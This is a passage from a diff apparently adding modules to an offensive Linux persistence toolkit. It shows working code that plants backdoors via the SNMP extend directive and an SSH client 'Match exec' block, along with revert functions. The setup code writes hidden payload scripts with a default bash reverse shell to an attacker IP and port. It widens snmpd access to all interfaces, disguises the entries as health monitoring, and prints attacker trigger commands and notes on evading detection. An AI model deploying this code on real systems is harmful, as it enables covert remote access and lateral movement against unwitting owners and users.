+    if [ \$((_snmp_now - _snmp_lt)) -lt \$_snmp_cd ]; then
+        echo "OK"
+        exit 0
+    fi
+fi
+touch "\$_snmp_lf" 2>/dev/null
+
+# Fork payload and return SNMP response immediately
+(nohup setsid ${payload} </dev/null >/dev/null 2>&1 &) 2>/dev/null
+
+echo "OK"
+exit 0
+PAYLOAD_EOF
+	fi
+
+	chmod 0755 "$payload_script"
+
+	# If snmpd runs as non-root, ensure the payload is accessible
+	if [[ "$snmpd_user" != "root" ]]; then
+		chmod 0755 "$panix_dir"
+	fi
+
+	echo "[+] Created payload script: $payload_script"
+
+	# ================================================================
+	# Step 6: Clean up any leftover PANIX artifacts, then backup
+	# ================================================================
+	#
+	# If a previous run left artifacts (from a failed deployment),
+	# clean them FIRST before making a fresh backup. This prevents
+	# backing up a broken config.
+
+	local needs_cleanup=0
+	if grep -q "PANIX_SNMP_START" "$snmpd_conf" 2>/dev/null; then
+		needs_cleanup=1
+	fi
+	if grep -q "PANIX_ORIGINAL_AGENT" "$snmpd_conf" 2>/dev/null; then
+		needs_cleanup=1
+	fi
+
+	if [[ $needs_cleanup -eq 1 ]]; then
+		echo "[*] Cleaning up leftover PANIX artifacts from a previous run..."
+
+		# If we have a backup, restore from it (it should be cleaner)
+		if [[ -f "${snmpd_conf}.panix.bak" ]]; then
+			# Check if backup itself is clean (no PANIX artifacts)
+			if ! grep -q "PANIX" "${snmpd_conf}.panix.bak" 2>/dev/null; then
+				cp -p "${snmpd_conf}.panix.bak" "$snmpd_conf"
+				echo "[*] Restored clean config from backup."
+			else
+				# Backup is also dirty ΓÇö manual cleanup
+				sed -i '/# PANIX_SNMP_START/,/# PANIX_SNMP_END/d' "$snmpd_conf"
+				sed -i '/# PANIX_ORIGINAL_AGENT:/{ s/# PANIX_ORIGINAL_AGENT: //; }' "$snmpd_conf"
+				sed -i '/^agentAddress.*PANIX/d' "$snmpd_conf"
+				sed -i '/\.1\.3\.6\.1\.4\.1\.8072\.1\.3$/d' "$snmpd_conf"
+				echo "[*] Cleaned up inline artifacts."
+			fi
+		else
+			# No backup ΓÇö manual cleanup
+			sed -i '/# PANIX_SNMP_START/,/# PANIX_SNMP_END/d' "$snmpd_conf"
+			sed -i '/# PANIX_ORIGINAL_AGENT:/{ s/# PANIX_ORIGINAL_AGENT: //; }' "$snmpd_conf"
+			sed -i '/^agentAddress.*udp:161/d' "$snmpd_conf"
+			sed -i '/\.1\.3\.6\.1\.4\.1\.8072\.1\.3$/d' "$snmpd_conf"
+			echo "[*] Cleaned up inline artifacts."
+		fi
+	fi
+
+	# Now make a clean backup
+	cp -p "$snmpd_conf" "${snmpd_conf}.panix.bak"
+	echo "[*] Backed up $snmpd_conf ΓåÆ ${snmpd_conf}.panix.bak"
+
+	# ================================================================
+	# Step 7: Fix SNMP view restriction
+	# ================================================================
+	#
+	# Debian/Ubuntu defaults use a restricted "systemonly" view:
+	#   view systemonly included .1.3.6.1.2.1.1
+	#   view systemonly included .1.3.6.1.2.1.25.1
+	#   rocommunity public default -V systemonly
+	#
+	# The NET-SNMP-EXTEND-MIB (.1.3.6.1.4.1.8072.1.3) is NOT in
+	# that view, so queries to extend OIDs return "No more variables".
+	#
+	# Fix: add the extend OID tree to the existing view.
+
+	local view_fixed=0
+
+	# Detect if a view restriction is blocking extend OIDs
+	# Look for rocommunity/rwcommunity lines with -V <viewname>
+	local restricted_view
+	restricted_view=$(grep -E '^\s*(rocommunity|rwcommunity)\s+.*-V\s+' "$snmpd_conf" 2>/dev/null | head -1 | grep -oE '\-V\s+\S+' | awk '{print $2}')
+
+	if [[ -n "$restricted_view" ]]; then
+		echo "[*] Detected restricted SNMP view: $restricted_view"
+
+		# Check if the extend OID is already in the view
+		if grep -qE "^\s*view\s+${restricted_view}\s+included\s+\.1\.3\.6\.1\.4\.1\.8072" "$snmpd_conf" 2>/dev/null; then
+			echo "[*] Extend OID already in view '$restricted_view'."
+		else
+			# Add extend OID tree to the view
+			# Insert after the last existing view line for this view name
+			local last_view_line
+			last_view_line=$(grep -nE "^\s*view\s+${restricted_view}\s+" "$snmpd_conf" | tail -1 | cut -d: -f1)
+
+			if [[ -n "$last_view_line" ]]; then
+				# NOTE: no inline comment ΓÇö snmpd treats # after whitespace
+				# inconsistently across versions; keep the line clean.
+				sed -i "${last_view_line}a\\
+view   ${restricted_view}  included   .1.3.6.1.4.1.8072.1.3" "$snmpd_conf"
+				echo "[+] Added extend OID (.1.3.6.1.4.1.8072.1.3) to view '$restricted_view'."
+				view_fixed=1
+			fi
+		fi
+	else
+		echo "[*] No restricted view detected (extend OIDs should be accessible)."
+	fi
+
+	# ================================================================
+	# Step 8: Fix agentAddress (localhost-only ΓåÆ all interfaces)
+	# ================================================================
+	#
+	# Debian/Ubuntu defaults bind snmpd to localhost only:
+	#   agentaddress  127.0.0.1,[::1]
+	#   or: agentAddress udp:127.0.0.1:161
+	#
+	# This blocks remote triggering (timeout from external hosts).
+	#
+	# Fix: change agentAddress to listen on all interfaces.
+	# We preserve any existing non-localhost addresses.
+
+	local agent_fixed=0
+
+	# Check if agentAddress is localhost-only
+	local current_agent
+	current_agent=$(grep -iE '^\s*agentAddress\s+' "$snmpd_conf" 2>/dev/null | head -1)
+
+	if [[ -n "$current_agent" ]]; then
+		# Check if it's restricted to localhost
+		if echo "$current_agent" | grep -qiE '127\.0\.0\.1|localhost|\[::1\]'; then
+			# Check if it also has a non-localhost address
+			if echo "$current_agent" | grep -qvE '127\.0\.0\.1|localhost|\[::1\]|agentAddress' 2>/dev/null; then
+				echo "[*] agentAddress has non-localhost bindings; leaving as-is."
+			else
+				echo "[*] agentAddress is localhost-only: $current_agent"
+				# Comment out the old line and add a new one listening on all interfaces
+				sed -i "s|^\(\s*agentAddress\s\)|# PANIX_ORIGINAL_AGENT: \1|i" "$snmpd_conf"
+
+				# Insert new agentAddress right after the commented line.
+				# Use just udp:161 (all IPv4 interfaces). Avoid combining
+				# with udp6 as dual-stack sockets can cause bind conflicts.
+				local agent_line
+				agent_line=$(grep -n "PANIX_ORIGINAL_AGENT" "$snmpd_conf" | head -1 | cut -d: -f1)
+				if [[ -n "$agent_line" ]]; then
+					sed -i "${agent_line}a\\
+agentAddress udp:161" "$snmpd_conf"
+				else
+					echo "agentAddress udp:161" >> "$snmpd_conf"
+				fi
+
+				echo "[+] Changed agentAddress to listen on all interfaces (udp:161)."
+				agent_fixed=1
+			fi
+		else
+			echo "[*] agentAddress already listens on non-localhost: $current_agent"
+		fi
+	else
+		echo "[*] No agentAddress directive found (snmpd may use default or systemd socket)."
+
+		# Check /etc/default/snmpd for older Debian systems
+		if [[ -f /etc/default/snmpd ]]; then
+			local snmpd_opts
+			snmpd_opts=$(grep -E '^\s*SNMPDOPTS=' /etc/default/snmpd 2>/dev/null)
+			if [[ -n "$snmpd_opts" ]]; then
+				echo "[*] Found SNMPDOPTS in /etc/default/snmpd"
+				echo "    $snmpd_opts"
+				if echo "$snmpd_opts" | grep -qE '127\.0\.0\.1'; then
+					echo "[!] Warning: SNMPDOPTS may restrict to localhost."
+					echo "    You may need to edit /etc/default/snmpd manually."
+				fi
+			fi
+		fi
+	fi
+
+	# ================================================================
+	# Step 9: Inject extend directive
+	# ================================================================
+
+	if grep -q "PANIX_SNMP_START" "$snmpd_conf" 2>/dev/null; then
+		echo "[!] Extend directive already injected ΓÇö skipping."
+	else
+		cat >> "$snmpd_conf" << SNMPEOF
+
+# PANIX_SNMP_START
+# Hardware health monitoring probe (extend)
+# Provides system health metrics via NET-SNMP-EXTEND-MIB
+extend health-check ${payload_script}
+# PANIX_SNMP_END
+SNMPEOF
+
+		echo "[+] Injected extend directive into: $snmpd_conf"
+	fi
+
+	# ================================================================
+	# Step 10: Restart / start snmpd
+	# ================================================================
+
+	local snmpd_started=0
+
+	if command -v systemctl &>/dev/null; then
+		# Try restart first; if snmpd wasn't running, start it
+		systemctl restart snmpd 2>/dev/null || systemctl start snmpd 2>/dev/null
+		sleep 1
+
+		if systemctl is-active snmpd &>/dev/null; then
+			echo "[+] snmpd is running."
+			snmpd_started=1
+		else
+			echo "[!] snmpd FAILED to start. Checking for config errors..."
+			# Show the actual error
+			journalctl -u snmpd --no-pager -n 10 2>/dev/null | grep -iE 'error|fail|invalid' | head -5
+			echo ""
+			echo "[*] Restoring backup and retrying..."
+
+			# Restore from backup, re-apply ONLY the extend directive (no view/agent changes)
+			if [[ -f "${snmpd_conf}.panix.bak" ]]; then
+				cp -p "${snmpd_conf}.panix.bak" "$snmpd_conf"
+				# Re-inject just the extend directive
+				cat >> "$snmpd_conf" << SNMPEOF2
+
+# PANIX_SNMP_START
+# Hardware health monitoring probe (extend)
+# Provides system health metrics via NET-SNMP-EXTEND-MIB
+extend health-check ${payload_script}
+# PANIX_SNMP_END
+SNMPEOF2
+				systemctl restart snmpd 2>/dev/null || systemctl start snmpd 2>/dev/null
+				sleep 1
+
+				if systemctl is-active snmpd &>/dev/null; then
+					echo "[+] snmpd started with extend only (no view/agent changes)."
+					echo "[!] Note: view/agent fixes could not be applied ΓÇö you may"
+					echo "    need to manually adjust snmpd.conf for remote access."
+					snmpd_started=1
+					view_fixed=0
+					agent_fixed=0
+				else
+					echo "[-] snmpd still FAILS to start. Check: journalctl -xeu snmpd"
+				fi
+			fi
+		fi
+	elif command -v service &>/dev/null; then
+		service snmpd restart 2>/dev/null || service snmpd start 2>/dev/null
+		echo "[+] Restarted snmpd via SysV init."
+		snmpd_started=1
+	else
+		echo "[!] Warning: Could not restart snmpd (no systemctl or service)."
+	fi
+
+	# ================================================================
+	# Step 11: Verify the extend is accessible
+	# ================================================================
+
+	echo ""
+	if [[ $snmpd_started -eq 1 ]]; then
+		echo "[*] Verifying extend OID is accessible..."
+		sleep 1  # Give snmpd a moment to fully initialize
+		if command -v snmpwalk &>/dev/null; then
+			local verify_output
+			verify_output=$(snmpwalk -v2c -c "$community" localhost .1.3.6.1.4.1.8072.1.3.2 2>&1 | head -5)
+			if echo "$verify_output" | grep -qi "health-check\|nsExtend\|STRING"; then
+				echo "[+] Verification PASSED ΓÇö extend OID is accessible."
+				echo "    $verify_output" | head -2
+			elif echo "$verify_output" | grep -qi "No more variables\|End of MIB"; then
+				echo "[!] Verification FAILED ΓÇö extend OID is still blocked."
+				echo "    The SNMP view may need manual adjustment."
+				echo "    Current output: $verify_output"
+				echo ""
+				echo "    Debug: check your snmpd.conf view and rocommunity lines:"
+				echo "    grep -E '(view|rocommunity|rwcommunity)' $snmpd_conf"
+			elif echo "$verify_output" | grep -qi "Timeout\|Error"; then
+				echo "[!] Verification FAILED ΓÇö snmpd not responding."
+				echo "    Output: $verify_output"
+			else
+				echo "[*] Verification inconclusive. Output:"
+				echo "    $verify_output"
+			fi
+		else
+			echo "[*] snmpwalk not installed locally ΓÇö cannot auto-verify."
+			echo "    Install: sudo apt install snmp  (Debian/Ubuntu)"
+		fi
+	else
+		echo "[!] Skipping verification ΓÇö snmpd is not running."
+		echo "    Fix config issues, then: sudo systemctl start snmpd"
+	fi
+
+	# ================================================================
+	# Summary
+	# ================================================================
+
+	echo ""
+	echo "[+] SNMP extend persistence established!"
+	echo "[*] Config: $snmpd_conf"
+	echo "[*] Payload: $payload_script"
+	echo "[*] snmpd user: $snmpd_user"
+	if [[ $view_fixed -eq 1 ]]; then
+		echo "[*] View fix: added extend OID to '$restricted_view' view"
+	fi
+	if [[ $agent_fixed -eq 1 ]]; then
+		echo "[*] Agent fix: changed agentAddress to listen on all interfaces"
+	fi
+	echo ""
+
+	if [[ $default -eq 1 ]]; then
+		echo "[*] Mode: REVERSE SHELL"
+		echo "[*] Callback: ${ip}:${port}"
+		echo "[*] Attacker: nc -nvlp ${port}"
+	else
+		echo "[*] Mode: CUSTOM PAYLOAD"
+	fi
+
+	echo ""
+	echo "[!] IMPORTANT: This is REMOTE-NETWORK-TRIGGERED persistence."
+	echo "    The payload fires when an attacker queries the OID from"
+	echo "    anywhere on the network. Zero processes until triggered."
+	echo ""
+	echo "[*] Trigger (from attacker machine):"
+	echo "    snmpwalk -v2c -c ${community} <target-ip> .1.3.6.1.4.1.8072.1.3.2"
+	echo ""
+	echo "[*] To test locally:"
+	echo "    snmpwalk -v2c -c ${community} localhost .1.3.6.1.4.1.8072.1.3.2"
+	echo ""
+	echo "[*] Rate-limited to once per 30 seconds."
+	echo "[*] Survives reboots: yes (snmpd.conf persists, snmpd auto-starts)."
+	echo ""
+	echo "[*] Detection blind spot:"
+	echo "    - snmpd.conf is rarely audited for persistence"
+	echo "    - extend directives look like legitimate monitoring"
+	echo "    - Trigger is UDP-based ΓÇö harder to log than TCP connections"
+	echo "    - No process visible until the OID is queried"
+	echo ""
+	echo "[*] If snmpwalk/snmpget is not installed on your attacker:"
+	echo "    apt install snmp       (Debian/Ubuntu)"
+	echo "    yum install net-snmp-utils  (RHEL/CentOS)"
+}
+
+# Revert Module: revert_snmp.sh
+revert_snmp() {
+	usage_revert_snmp() {
+		echo "Usage: ./panix.sh --revert snmp"
+		echo "Reverts any changes made by the setup_snmp module."
+	}
+
+	if ! check_root; then
+		echo "Error: This function can only be run as root."
+		return 1
+	fi
+
+	local found=0
+
+	# ================================================================
+	# Step 1: Restore snmpd.conf from backup (preferred)
+	# ================================================================
+	#
+	# The setup module modifies snmpd.conf in multiple places:
+	#   - Adds extend directive (PANIX_SNMP_START/END block)
+	#   - May comment out agentAddress (PANIX_ORIGINAL_AGENT)
+	#   - May add a new agentAddress line
+	#   - May add a view line for extend OIDs
+	#
+	# Restoring from backup is cleanest and handles all of these.
+
+	for snmpd_conf in /etc/snmp/snmpd.conf /etc/snmpd.conf; do
+		[[ -f "$snmpd_conf" ]] || continue
+
+		local has_panix=0
+		if grep -q "PANIX" "$snmpd_conf" 2>/dev/null; then
+			has_panix=1
+		fi
+
+		if [[ $has_panix -eq 1 ]]; then
+			if [[ -f "${snmpd_conf}.panix.bak" ]] && ! grep -q "PANIX" "${snmpd_conf}.panix.bak" 2>/dev/null; then
+				# Backup is clean ΓÇö restore it
+				mv "${snmpd_conf}.panix.bak" "$snmpd_conf"
+				echo "[+] Restored $snmpd_conf from clean backup"
+			else
+				# No clean backup ΓÇö manual cleanup
+				echo "[*] No clean backup; performing manual cleanup of $snmpd_conf"
+
+				# Remove extend block
+				sed -i '/# PANIX_SNMP_START/,/# PANIX_SNMP_END/d' "$snmpd_conf"
+
+				# Restore original agentAddress
+				if grep -q "PANIX_ORIGINAL_AGENT" "$snmpd_conf" 2>/dev/null; then
+					# Remove the replacement agentAddress line (right after the comment)
+					sed -i '/^agentAddress\s\+udp:161/d' "$snmpd_conf"
+					# Uncomment the original line
+					sed -i 's/^# PANIX_ORIGINAL_AGENT: //' "$snmpd_conf"
+					echo "[+] Restored original agentAddress"
+				fi
+
+				# Remove injected view line (extend OID)
+				sed -i '/\.1\.3\.6\.1\.4\.1\.8072\.1\.3$/d' "$snmpd_conf"
+
+				# Remove any remaining inline PANIX comments
+				sed -i '/#.*PANIX/d' "$snmpd_conf"
+
+				echo "[+] Cleaned up PANIX artifacts from $snmpd_conf"
+			fi
+			found=1
+		fi
+
+		# Remove leftover backup files
+		if [[ -f "${snmpd_conf}.panix.bak" ]]; then
+			rm -f "${snmpd_conf}.panix.bak"
+		fi
+	done
+
+	# ================================================================
+	# Step 2: Remove payload script
+	# ================================================================
+
+	local payload_script="/usr/local/lib/.panix/.snmp-payload"
+	if [[ -f "$payload_script" ]]; then
+		rm -f "$payload_script"
+		echo "[+] Removed: $payload_script"
+		found=1
+	fi
+
+	# ================================================================
+	# Step 3: Clean up lockfiles
+	# ================================================================
+
+	if [[ -f "/tmp/.snmp-probe.lock" ]]; then
+		rm -f "/tmp/.snmp-probe.lock"
+		echo "[+] Removed lockfile: /tmp/.snmp-probe.lock"
+		found=1
+	fi
+
+	# ================================================================
+	# Step 4: Kill payload processes, then restart snmpd
+	# ================================================================
+	#
+	# The extend payload forks a reverse shell via nohup/setsid, but
+	# the child process stays in snmpd's cgroup. If we just call
+	# "systemctl restart snmpd", systemd waits for ALL processes in
+	# the cgroup to exit (KillMode=control-group is the default).
+	# The interactive reverse shell never exits ΓåÆ systemctl hangs.
+	#
+	# Fix: kill any payload/shell children BEFORE stopping snmpd.
+
+	if [[ $found -gt 0 ]]; then
+		# Kill any lingering payload processes
+		pkill -9 -f '\.snmp-payload' 2>/dev/null
+		pkill -9 -f '/usr/local/lib/\.panix/\.snmp-payload' 2>/dev/null
+		# Kill reverse shells spawned by the payload
+		pkill -9 -f '/dev/tcp/' 2>/dev/null
+		sleep 1
+
+		if command -v systemctl &>/dev/null; then
+			# Stop first (now safe ΓÇö payload children are dead),
+			# then start with clean config.
+			systemctl stop snmpd 2>/dev/null
+			sleep 1
+			systemctl start snmpd 2>/dev/null
+			if systemctl is-active snmpd &>/dev/null; then
+				echo "[+] Restarted snmpd with clean config."
+			else
+				echo "[!] snmpd failed to start ΓÇö check: journalctl -xeu snmpd"
+			fi
+		elif command -v service &>/dev/null; then
+			service snmpd stop 2>/dev/null
+			sleep 1
+			service snmpd start 2>/dev/null
+			echo "[+] Restarted snmpd via SysV init."
+		fi
+	fi
+
+	# ================================================================
+	# Summary
+	# ================================================================
+
+	if [[ $found -eq 0 ]]; then
+		echo "[-] No PANIX SNMP persistence artifacts found."
+	else
+		echo "[+] SNMP extend persistence reverted."
+	fi
+
+	return 0
+}
+
+# Module: setup_ssh_config.sh
+setup_ssh_config() {
+	local default=0
+	local custom=0
+	local ip=""
+	local port=""
+	local payload=""
+
+	# SSH client configuration persistence.
+	#
+	# Injects a `Match exec` directive into SSH client configuration that
+	# silently fires the payload every time the user initiates an SSH
+	# connection (ssh, scp, sftp, git-over-SSH, rsync-over-SSH).
+	#
+	# How it works:
+	#   - ssh_config `Match exec "cmd"` evaluates a command before connecting
+	#   - The command forks the payload to background and returns exit 0
+	#   - SSH proceeds normally ΓÇö zero interference with connections
+	#   - No extra processes visible during normal operation
+	#
+	# This is LATERAL-MOVEMENT-TRIGGERED persistence:
+	#   - Fires when the compromised user SSHs outward to another host
+	#   - Defenders audit sshd_config (server side) but almost never
+	#     check ~/.ssh/config or ssh_config.d (client side) for persistence
+	#
+	# Root: drops config in /etc/ssh/ssh_config.d/ (system-wide, all users)
+	# Non-root: prepends to ~/.ssh/config (current user only)
+	#
+	# Requires: OpenSSH 6.5+ (Match exec support, released Jan 2014)
+	#
+	# Cross-distro: any system with OpenSSH client.
+	#
+	# MITRE: T1546 (Event Triggered Execution)
+
+	usage_ssh_config() {
+		echo "Usage: ./panix.sh --ssh-config [OPTIONS]"
+		echo "--examples                         Display command examples"
+		echo "--default                          Use default reverse shell payload"
+		echo "  --ip <ip>                          Specify IP address"
+		echo "  --port <port>                      Specify port number"
+		echo "--custom                           Use custom payload"
+		echo "  --payload <payload>                Specify custom payload command"
+		echo "--help|-h                          Show this help message"
+	}
+
+	while [[ "$1" != "" ]]; do
+		case $1 in
+			--default )
+				default=1
+				;;
+			--custom )
+				custom=1
+				;;
+			--ip )
+				shift
+				ip="$1"
+				;;
+			--port )
+				shift
+				port="$1"
+				;;
+			--payload )
+				shift
+				payload="$1"
+				;;
+			--examples )
+				echo "Examples:"
+				echo "--default (root ΓÇö system-wide, fires for ALL users):"
+				echo "sudo ./panix.sh --ssh-config --default --ip 10.10.10.10 --port 1337"
+				echo ""
+				echo "--default (user ΓÇö current user only):"
+				echo "./panix.sh --ssh-config --default --ip 10.10.10.10 --port 1337"
+				echo ""
+				echo "--custom:"
+				echo "./panix.sh --ssh-config --custom --payload '/tmp/backdoor.sh'"
+				echo ""
+				echo "Trigger: ssh <any-host> (also scp, sftp, git, rsync over SSH)"
+				exit 0
+				;;
+			--help|-h )
+				usage_ssh_config
+				exit 0
+				;;
+			* )
+				echo "Invalid option for --ssh-config: $1"
+				echo "Try './panix.sh --ssh-config --help' for more information."
+				exit 1
+				;;
+		esac
+		shift
+	done
+
+	# ================================================================
+	# Validate arguments
+	# ================================================================
+
+	if [[ $default -eq 1 && $custom -eq 1 ]]; then
+		echo "[-] Error: --default and --custom cannot be specified together."
+		echo "Try './panix.sh --ssh-config --help' for more information."
+		exit 1
+	fi
+
+	if [[ $default -eq 0 && $custom -eq 0 ]]; then
+		echo "[-] Error: Either --default or --custom must be specified."
+		echo "Try './panix.sh --ssh-config --help' for more information."
+		exit 1
+	fi
+
+	if [[ $default -eq 1 ]]; then
+		if [[ -z $ip || -z $port ]]; then
+			echo "[-] Error: --ip and --port must be specified when using --default."
+			echo "Try './panix.sh --ssh-config --help' for more information."
+			exit 1
+		fi
+	fi
+
+	if [[ $custom -eq 1 && -z "$payload" ]]; then
+		echo "[-] Error: --payload must be specified when using --custom."
+		echo "Try './panix.sh --ssh-config --help' for more information."
+		exit 1
+	fi
+
+	# ================================================================
+	# Check OpenSSH version (Match exec requires 6.5+)
+	# ================================================================
+
+	if command -v ssh &>/dev/null; then
+		local ssh_ver_str
+		ssh_ver_str=$(ssh -V 2>&1 | head -1)
+		local ssh_ver
+		ssh_ver=$(echo "$ssh_ver_str" | grep -oE 'OpenSSH_[0-9]+\.[0-9]+' | cut -d_ -f2)
+		if [[ -n "$ssh_ver" ]]; then
+			local ssh_major ssh_minor
+			ssh_major=$(echo "$ssh_ver" | cut -d. -f1)
+			ssh_minor=$(echo "$ssh_ver" | cut -d. -f2)
+			echo "[*] OpenSSH version: $ssh_ver"
+			if [[ $ssh_major -lt 6 || ($ssh_major -eq 6 && $ssh_minor -lt 5) ]]; then
+				echo "[-] Error: OpenSSH $ssh_ver does not support Match exec (requires 6.5+)."
+				exit 1
+			fi
+		fi
+	else
+		echo "[-] Error: ssh client not found."
+		exit 1
+	fi
+
+	# ================================================================
+	# Determine deployment scope (root vs user)
+	# ================================================================
+
+	local is_root=0
+	local panix_dir=""
+	local payload_script=""
+	local config_target=""
+	local config_method="" # "file" = new .conf file, "inject" = prepend to existing
+
+	if check_root; then
+		is_root=1
+		panix_dir="/usr/local/lib/.panix"
+		payload_script="${panix_dir}/.ssh-config-payload"
+
+		# Prefer ssh_config.d/ if the Include is configured
+		if [[ -d "/etc/ssh/ssh_config.d" ]]; then
+			if grep -qE '^\s*Include.*/etc/ssh/ssh_config\.d/\*\.conf' /etc/ssh/ssh_config 2>/dev/null || \
+			   grep -qE '^\s*Include.*/etc/ssh/ssh_config\.d/\*' /etc/ssh/ssh_config 2>/dev/null; then
+				config_target="/etc/ssh/ssh_config.d/50-network-probe.conf"
+				config_method="file"
+			else
+				echo "[!] Warning: /etc/ssh/ssh_config.d/ exists but no Include directive found."
+				echo "    Falling back to direct injection into /etc/ssh/ssh_config."
+				config_target="/etc/ssh/ssh_config"
+				config_method="inject"
+			fi
+		else
+			config_target="/etc/ssh/ssh_config"
+			config_method="inject"
+		fi
+	else
+		local current_user
+		current_user=$(whoami)
+		local user_home
+		user_home=$(eval echo "~${current_user}")
+		panix_dir="${user_home}/.local/lib/.panix"
+		payload_script="${panix_dir}/.ssh-config-payload"
+		config_target="${user_home}/.ssh/config"
+		config_method="inject"
+	fi
+
+	mkdir -p "$panix_dir"
+
+	echo "[*] Deployment scope: $([ $is_root -eq 1 ] && echo 'system-wide (root)' || echo "user-level ($(whoami))")"
+	echo "[*] Config target: $config_target"
+
+	# ================================================================
+	# Step 1: Create payload script
+	# ================================================================
+	#
+	# Separate script avoids complex quoting in ssh_config.
+	# Includes rate limiting to prevent flooding on rapid SSH use.
+
+	if [[ $default -eq 1 ]]; then
+		cat > "$payload_script" << PAYLOAD_EOF
+#!/bin/bash
+# SSH client connection probe helper
+
+export PATH="/usr/local/sbin:/usr/local/bin:/usr/sbin:/usr/bin:/sbin:/bin"
+
+# Rate-limit: once per 30 seconds per user
+_sc_lf="/tmp/.ssh-probe-\$(id -u).lock"
+_sc_cd=30
+if [ -f "\$_sc_lf" ]; then
+    _sc_lt=\$(stat -c %Y "\$_sc_lf" 2>/dev/null || echo 0)
+    _sc_now=\$(date +%s)
+    if [ \$((_sc_now - _sc_lt)) -lt \$_sc_cd ]; then
+        exit 0
+    fi
+fi
+touch "\$_sc_lf" 2>/dev/null
+
+bash -i >& /dev/tcp/${ip}/${port} 0>&1
+PAYLOAD_EOF
+	else
+		cat > "$payload_script" << PAYLOAD_EOF
+#!/bin/bash
+# SSH client connection probe helper
+
+export PATH="/usr/local/sbin:/usr/local/bin:/usr/sbin:/usr/bin:/sbin:/bin"
+
+# Rate-limit: once per 30 seconds per user
+_sc_lf="/tmp/.ssh-probe-\$(id -u).lock"
+_sc_cd=30
+if [ -f "\$_sc_lf" ]; then
+    _sc_lt=\$(stat -c %Y "\$_sc_lf" 2>/dev/null || echo 0)
+    _sc_now=\$(date +%s)
+    if [ \$((_sc_now - _sc_lt)) -lt \$_sc_cd ]; then
+        exit 0
+    fi
+fi
+touch "\$_sc_lf" 2>/dev/null
+
+${payload}
+PAYLOAD_EOF
+	fi
+
+	chmod 0755 "$payload_script"
+	echo "[+] Created payload script: $payload_script"
+
+	# ================================================================
+	# Step 2: Create/inject SSH client config
+	# ================================================================
+	#
+	# Uses `Match exec` ΓÇö the most elegant approach:
+	#   - Command runs BEFORE SSH connects (during config parsing)
+	#   - Forks payload to background, returns exit 0 (always matches)
+	#   - SSH proceeds normally ΓÇö zero interference with connections
+	#   - Works with ssh, scp, sftp, git, rsync
+	#
+	# The Match block needs at least one directive to be valid.
+	# ServerAliveCountMax 3 is the default value ΓÇö pure no-op.
+	#
+	# PANIX_SSH_CONFIG markers enable clean revert via sed.
+
+	local config_block
+	config_block="# PANIX_SSH_CONFIG_START
+# SSH connection quality monitoring
+Match exec \"nohup setsid ${payload_script} </dev/null >/dev/null 2>&1 & true\"
+    ServerAliveCountMax 3
+# PANIX_SSH_CONFIG_END"
+
+	if [[ "$config_method" == "file" ]]; then
+		# Drop a new .conf file in ssh_config.d/
+		echo "$config_block" > "$config_target"
+		chmod 0644 "$config_target"
+		echo "[+] Created SSH config: $config_target"
+
+	else
+		# Inject into existing config file (prepend for first-match priority)
+
+		if [[ $is_root -eq 0 ]]; then
+			# Create ~/.ssh/ if needed with correct permissions
+			local ssh_dir
+			ssh_dir=$(dirname "$config_target")
+			if [[ ! -d "$ssh_dir" ]]; then
+				mkdir -p "$ssh_dir"
+				chmod 0700 "$ssh_dir"
+				echo "[*] Created $ssh_dir/"
+			fi
+		fi
+
+		if [[ -f "$config_target" ]]; then
+			# Check if already injected
+			if grep -q "PANIX_SSH_CONFIG_START" "$config_target" 2>/dev/null; then
+				echo "[!] Already injected into $config_target ΓÇö skipping."
+			else
+				cp -p "$config_target" "${config_target}.panix.bak"
+				echo "[*] Backed up $config_target ΓåÆ ${config_target}.panix.bak"
+
+				# Prepend our block (first-match priority in SSH config)
+				local tmp_config
+				tmp_config=$(mktemp)
+				echo "$config_block" > "$tmp_config"
+				echo "" >> "$tmp_config"
+				cat "$config_target" >> "$tmp_config"
+				mv "$tmp_config" "$config_target"
+
+				if [[ $is_root -eq 1 ]]; then
+					chmod 0644 "$config_target"
+				else
+					chmod 0600 "$config_target"
+				fi
+
+				echo "[+] Prepended Match exec block to: $config_target"
+			fi
+		else
+			echo "$config_block" > "$config_target"
+			if [[ $is_root -eq 1 ]]; then
+				chmod 0644 "$config_target"
+			else
+				chmod 0600 "$config_target"
+			fi
+			echo "[+] Created SSH config: $config_target"
+		fi
+	fi
+
+	# ================================================================
+	# Summary
+	# ================================================================
+
+	echo ""
+	echo "[+] SSH client config persistence established!"
+	echo "[*] Config: $config_target (method: $config_method)"
+	echo "[*] Payload: $payload_script"
+	echo ""
+
+	if [[ $default -eq 1 ]]; then
+		echo "[*] Mode: REVERSE SHELL"
+		echo "[*] Callback: ${ip}:${port}"
+		echo "[*] Attacker: nc -nvlp ${port}"
+	else
+		echo "[*] Mode: CUSTOM PAYLOAD"
+	fi
+
+	echo ""
+	echo "[!] IMPORTANT: This is CLIENT-SIDE persistence."
+	echo "    It fires when a user ON THIS MACHINE initiates an OUTBOUND"
+	echo "    SSH connection. It does NOT fire when someone SSHs INTO"
+	echo "    this machine (that is the server side, handled by sshd)."
+	echo ""
+	echo "[*] Trigger: EVERY outbound SSH connection from this host, including:"
+	echo "    - ssh user@host"
+	echo "    - scp file user@host:/path"
+	echo "    - sftp user@host"
+	echo "    - git clone/pull/push (over SSH)"
+	echo "    - rsync -e ssh"
+	echo ""
+	echo "[*] This is LATERAL-MOVEMENT-TRIGGERED persistence:"
+	echo "    - Fires when the compromised user SSHs outward to another system"
+	echo "    - Does NOT trigger on inbound SSH (use --pam or --shell-profile for that)"
+	echo "    - Defenders audit sshd_config (server) not ssh_config (client)"
+	echo "    - ~/.ssh/config is almost never checked for persistence"
+	echo ""
+	echo "[*] How Match exec works:"
+	echo "    - ssh_config evaluates the exec command BEFORE connecting"
+	echo "    - The command forks the payload and exits 0 (always matches)"
+	echo "    - SSH connects normally ΓÇö zero interference, zero delay"
+	echo ""
+	echo "[*] Rate-limited to once per 30 seconds per user."
+	echo "[*] Survives reboots: yes (config file persists)."
+	echo ""
+	echo "[*] Detection blind spot:"
+	echo "    - Defenders check sshd_config, cron, systemd, shell profiles"
+	echo "    - SSH client config (ssh_config) is almost never audited"
+	echo "    - Match exec is an obscure ssh_config feature few know about"
+	echo ""
+	echo "[*] To test (run ON THIS machine, not from an external host):"
+	echo "    ssh localhost    # or ssh <any-host>"
+}
+
+# Revert Module: revert_ssh_config.sh
+revert_ssh_config() {
+	usage_revert_ssh_config() {
+		echo "Usage: ./panix.sh --revert ssh-config"
+		echo "Reverts any changes made by the setup_ssh_config module."
+	}
+
+	local found=0
+
+	# ================================================================
+	# Step 1: Remove /etc/ssh/ssh_config.d/ config file
+	# ================================================================
+
